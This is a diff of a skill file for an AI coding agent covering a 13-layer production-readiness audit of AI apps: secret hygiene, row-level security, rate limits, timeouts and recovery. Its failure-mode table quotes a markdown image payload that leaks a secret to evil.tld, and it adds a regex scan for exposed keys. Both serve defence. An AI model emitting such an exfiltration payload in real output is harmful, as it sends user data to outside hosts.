@@ -12,71 +12,73 @@ description: >-
 
 *From prototype to production, layer by layer.*
 
-## 1. Intended Role & Domain
-- **Primary Domain**: Production AI Application Architecture, Hardening, and Readiness Audits
-- **Target Roles**: Full-Stack AI Engineer, Solutions Architect, Technical Founder
+## 1. Scope & Routing Boundaries
+- **Use for**: Full-stack AI readiness audits (Next.js, FastAPI, Supabase/Postgres, Vercel/Cloud Run, LLM gateways), taking AI prototypes through all 13 infrastructure layers, or systematic study/assessment of production AI controls.
 - **Supported Invocations**: `/ai-production`
+- **Do NOT use for**: Isolated CSS tweaks, pure GPU inference cluster tuning (`ai-inference-infrastructure`), or deep retrieval/embedding tuning (`ai-rag-retrieval-engineering`).
 
-## 2. Activation Conditions & Exclusions
-- **Direct Triggers**: `"AI production"`, `"ai-production"`, `"13 layers"`, `"production AI app"`, `"audit AI app"`, `"production readiness"`.
-- **Contextual Inferences**: User is taking an AI prototype (e.g., built with Next.js, FastAPI, Supabase, OpenAI/Anthropic/Gemini) to production, or wants to audit an existing AI codebase for missing security, rate-limiting, caching, observability, or recovery layers.
-- **Explicit Exclusions**:
-  - Do NOT use for isolated CSS/UI styling tweaks unrelated to production architecture.
+## 2. Veteran Mental Model: Request-Travel Blast-Radius Audit
+AI coding assistants take builders through Layers 1–3 in an afternoon; **real production failures erupt across Layers 4–13**. Audit every AI feature by tracing a single user request end-to-end and asking at each boundary: *"What happens if a malicious user, a retry storm, or an upstream 503 hits this exact hop?"*
+
+- **Secret & Authority Boundary (L1–L4, L8)**: Prompts, model keys, and RAG tenant filters belong strictly server-side behind verified JWTs and PostgreSQL Row-Level Security (RLS).
+- **Cost & Time Boundary (L2, L9–L11)**: Validate payload size *before* calling a tokenizer or LLM, enforce per-tenant token/USD caps, attach `AbortController`/request timeouts, and cache deterministic embeddings/responses.
+- **Telemetry & Recovery Boundary (L12–L13)**: Pin model snapshot IDs, emit OpenTelemetry `gen_ai.*` traces, maintain a provider fallback + feature-flag kill switch, and test database restore drills.
 
 ## 3. The 13 Layers at a Glance
 
-Read the relevant layer file in `./layers/` when designing, implementing, or auditing that layer:
+Load only the specific `./layers/*.md` file needed for the active task to keep context sharp:
 
-| # | Layer | The One Question It Answers | Reference |
+| # | Layer | The Critical Production Question | Reference |
 | :--- | :--- | :--- | :--- |
-| 1 | **Frontend Foundations** | What does the user see and touch? | [01-frontend-foundations.md](./layers/01-frontend-foundations.md) |
-| 2 | **APIs & Backend Logic** | Where does the real work and secret stuff happen? | [02-apis-backend-logic.md](./layers/02-apis-backend-logic.md) |
-| 3 | **Database & Storage** | Where does data live, and in what shape? | [03-database-storage.md](./layers/03-database-storage.md) |
-| 4 | **Auth & Permissions** | Who are you, and what are you allowed to do? | [04-auth-permissions.md](./layers/04-auth-permissions.md) |
-| 5 | **Hosting & Deployment** | How does code on my laptop become a live URL? | [05-hosting-deployment.md](./layers/05-hosting-deployment.md) |
-| 6 | **Cloud & Compute** | What machines run my code, and how do I pay for them? | [06-cloud-compute.md](./layers/06-cloud-compute.md) |
-| 7 | **CI/CD & Version Control** | How do I ship changes safely, many times a day? | [07-ci-cd-version-control.md](./layers/07-ci-cd-version-control.md) |
-| 8 | **Security & RLS** | How do I stop people seeing or breaking what is not theirs? | [08-security-rls.md](./layers/08-security-rls.md) |
-| 9 | **Rate Limiting** | How do I stop one user, bot or bug from burning my budget? | [09-rate-limiting.md](./layers/09-rate-limiting.md) |
-| 10 | **Caching & CDN** | How do I make it fast and cheap by not repeating work? | [10-caching-cdn.md](./layers/10-caching-cdn.md) |
-| 11 | **Load Balancing & Scaling** | What happens when 10x users show up at once? | [11-load-balancing-scaling.md](./layers/11-load-balancing-scaling.md) |
-| 12 | **Error Tracking & Logs** | How do I know something broke before users tell me? | [12-error-tracking-logs.md](./layers/12-error-tracking-logs.md) |
-| 13 | **Availability & Recovery** | How do I come back when something big fails? | [13-availability-recovery.md](./layers/13-availability-recovery.md) |
+| 1 | **Frontend Foundations** | How do we stream safely without XSS or client secrets? | [01-frontend-foundations.md](./layers/01-frontend-foundations.md) |
+| 2 | **APIs & Backend Logic** | Are schemas, timeouts, and secrets enforced server-side? | [02-apis-backend-logic.md](./layers/02-apis-backend-logic.md) |
+| 3 | **Database & Storage** | How are chats, vectors, and audit logs modeled and indexed? | [03-database-storage.md](./layers/03-database-storage.md) |
+| 4 | **Auth & Permissions** | Who is the caller, and what tenants/tools may they invoke? | [04-auth-permissions.md](./layers/04-auth-permissions.md) |
+| 5 | **Hosting & Deployment** | How do preview envs, TLS, and zero-downtime deploys work? | [05-hosting-deployment.md](./layers/05-hosting-deployment.md) |
+| 6 | **Cloud & Compute** | Do serverless timeouts or cold starts break long LLM calls? | [06-cloud-compute.md](./layers/06-cloud-compute.md) |
+| 7 | **CI/CD & Version Control** | Are prompt/model diffs tested by evals before merging? | [07-ci-cd-version-control.md](./layers/07-ci-cd-version-control.md) |
+| 8 | **Security & RLS** | Can Tenant A ever read Tenant B's rows or vector chunks? | [08-security-rls.md](./layers/08-security-rls.md) |
+| 9 | **Rate Limiting** | What stops a bot or bug from burning $5k overnight? | [09-rate-limiting.md](./layers/09-rate-limiting.md) |
+| 10 | **Caching & CDN** | Are repeated embeddings, prompts, and assets cached? | [10-caching-cdn.md](./layers/10-caching-cdn.md) |
+| 11 | **Load Balancing & Scaling** | How do queues and workers absorb 10× concurrent bursts? | [11-load-balancing-scaling.md](./layers/11-load-balancing-scaling.md) |
+| 12 | **Error Tracking & Logs** | Do we trace `gen_ai.usage.*`, latency, and errors per request? | [12-error-tracking-logs.md](./layers/12-error-tracking-logs.md) |
+| 13 | **Availability & Recovery** | Can we fail over providers, kill-switch AI, and restore DBs? | [13-availability-recovery.md](./layers/13-availability-recovery.md) |
 
-## 4. Workflows
+## 4. Operating Modes & Pre-Launch Commands
 
 ### Mode A: Production Readiness Audit
-When asked to audit an AI app or repository:
-1. Inspect the codebase against Layers 1–13 in request-travel order.
-2. Flag critical AI-specific risks first:
-   - **Exposed API keys** in frontend/client bundles (Layer 1–2)
-   - **Missing Auth / RLS** allowing cross-tenant data leaks (Layer 4 & 8)
-   - **Missing Rate Limiting / Token Budgets** risking runaway LLM bills (Layer 9)
-   - **No Streaming / No Caching / No Error Tracking** (Layers 1, 10, 12)
-3. Deliver a prioritized remediation checklist referencing [03-next-steps.md](./references/03-next-steps.md).
+1. Run an automated hygiene sweep across the codebase before manual review:
+   ```powershell
+   python -c "import pathlib, re; pat=re.compile(r'NEXT_PUBLIC_.*KEY|VITE_.*KEY|sk-[A-Za-z0-9]{20,}|dangerouslySetInnerHTML'); hits=[f'{p}:{i+1}' for p in pathlib.Path('.').rglob('*') if p.suffix in {'.ts','.tsx','.js','.py','.env'} and 'node_modules' not in p.parts for i,l in enumerate(p.read_text(errors='ignore').splitlines()) if pat.search(l)]; print('\n'.join(hits) or 'No obvious secret/XSS patterns')"
+   ```
+2. Score Layers 1–13 as `Missing`, `Weak`, or `Solid` in request-travel order, prioritizing L1/L2 secret exposure, L8 missing RLS, L9 missing spend caps, and L13 missing timeouts/fallbacks.
+3. Deliver a prioritized remediation ledger grounded in [03-next-steps.md](./references/03-next-steps.md).
 
-### Mode B: Architecture & Implementation
-When building a new AI feature or app:
-1. Start from the user's current layer (usually Layers 1–3) and explicitly plan Layers 4–13 before launch.
-2. Load only the specific `./layers/*.md` files needed for the active task to keep context lean.
+### Mode B: Incremental Feature Architecture
+Plan Layers 4–13 alongside Layers 1–3 before launch: enforce server-side Zod/Pydantic payload caps (`max_length`), Redis/token-bucket rate limiting, EU AI Act Art. 50 AI-interaction disclosure in UI, and immutable model version pinning.
 
-### Mode C: Study & Assessment
-When the user wants to learn or test their knowledge:
-1. Use the 8-question exam and scenario in each `./layers/*.md` file.
-2. Verify answers against [02-answer-key.md](./references/02-answer-key.md) with one-line explanations.
-3. Reference [01-how-to-use.md](./references/01-how-to-use.md) or [00-full-guide.md](./references/00-full-guide.md) for the complete curriculum.
+### Mode C: Study & Mastery Assessment
+Walk through the 8-question exam and client scenario inside each `./layers/*.md` file, grade against [02-answer-key.md](./references/02-answer-key.md), and follow the 13-day study cadence in [01-how-to-use.md](./references/01-how-to-use.md) or the complete single-volume curriculum in [00-full-guide.md](./references/00-full-guide.md).
 
-## 5. Verification Gates & Quality Standards
-- **Layer Completeness Gate**: Every production AI app must address all 13 layers before launch—especially Layers 4 (Auth), 8 (RLS), 9 (Rate Limiting), 12 (Error Tracking), and 13 (Availability/Recovery).
-- **Zero-Secret-Leak Gate**: Confirm no LLM API keys, database service-role keys, or webhook secrets exist in client-side bundles or `NEXT_PUBLIC_*` / `VITE_*` variables.
-- **Cost & Abuse Gate**: Verify per-user/per-IP rate limits, token/spend caps, and prompt-size limits are enforced on the server before calling any LLM provider.
+## 5. Failure-Mode Matrix & Release Gates
 
-## 6. Anti-Patterns & Edge Cases
-- **Vibe-Coding Prototype Trap**: Shipping Layers 1–3 (UI + basic API + DB) to production without Layers 4–13, leading to leaked keys, runaway LLM bills, or cross-tenant data exposure.
-- **Unbounded Streaming / Missing Timeouts**: Calling LLM APIs without request timeouts, abort signals, or fallback models when upstream providers degrade.
-- **Raw HTML Rendering of LLM Output**: Rendering unescaped model output as HTML, creating XSS vulnerabilities.
+| Incident Pattern | Real-World Failure | Hard Gate Before Launch |
+| :--- | :--- | :--- |
+| **Client-Bundle Key Leak** | `NEXT_PUBLIC_OPENAI_KEY` scraped from JS bundle in 10 minutes | `0` LLM/service-role secrets in client build artifacts or `NEXT_PUBLIC_*`/`VITE_*` |
+| **Missing RLS on Embeddings** | User A's RAG query returns User B's private PDF chunks | Automated cross-tenant integration test proves Tenant A receives `0` rows from Tenant B |
+| **Runaway Retry / Token Bill** | Frontend double-submit + missing rate limit drains monthly quota | Server-side char cap + per-user Redis limiter + hard provider billing alert verified |
+| **Unescaped Markdown XSS / Exfil** | Model renders `<script>` or `![leak](https://evil.tld?q=secret)` | Strict CSP + HTML escaping + external image domain allowlist in markdown renderer |
+| **Unbounded Hanging Streams** | Upstream LLM stalls; Node/FastAPI workers exhaust file descriptors | Explicit connect/read timeouts + `AbortSignal` cleanup + fallback model tested |
 
-## 30-Year Veteran Mastery, Innovation & 2026–2040 Invariants
-- **Production Over Demo**: Prototype magic collapses without the 13 boring layers—explicit timeouts, rate limits, fallback models, RLS/tenant isolation, structured tracing, cost caps, and graceful degradation.
-- **Prompt/Model Version Control**: Version prompts, eval datasets, and model IDs like database migrations; shadow-test new models on real traffic before cutting over.
-- **Unit-Cost Economics**: Track tokens, latency (`TTFT`/`p95`), and cost *per successful business outcome* so scaling users never silently bankrupts margins.
+## 6. Antigravity Workflow Hooks (`/grill-me`, `/learn`, `/boost`, `/automatic-choose-skills`)
+- **`/grill-me` (Pre-Launch Readiness Gate)**: Ask one question at a time with defaults: (1) *Which database holds multi-tenant user or vector data, and is RLS tested by automated cross-tenant queries?* (2) *What is the hard per-user daily token/dollar cap and upstream LLM timeout?* (3) *What happens gracefully if the primary LLM provider returns 503 for 30 minutes?*
+- **`/boost` (Deep Reasoning Escalation)**: Engage `/boost` when untangling multi-layer production bottlenecks (e.g., streaming SSE proxies timing out behind Cloudflare/ALB, distributed rate-limiter race conditions, or zero-downtime pgvector schema migrations).
+- **`/learn` (Post-Incident Capture)**: Whenever an audit uncovers a recurring prototype blind spot (e.g., missing `AbortSignal` on Edge Functions or unpinned `*-latest` model aliases), codify the check in CI and distill the lesson for `learning_proposal.md`.
+- **`/automatic-choose-skills` Handoffs**:
+  - Deep agent tool loops & durable checkpointing -> `ai-agent-architect`
+  - RAG hybrid search & pre-filter ACLs -> `ai-rag-retrieval-engineering`
+  - CI evals, red-teaming & EU AI Act compliance -> `ai-evaluation-safety`
+  - GPU serving cluster & KV-cache tuning -> `ai-inference-infrastructure`
+  - Deep OWASP security audit -> `appsec-owasp-audit`
+  - Postgres indexing, pooling & RLS tuning -> `database-postgresql-performance-optimization`
+  - SLO error budgets, alerting & DR drills -> `site-reliability-sre`
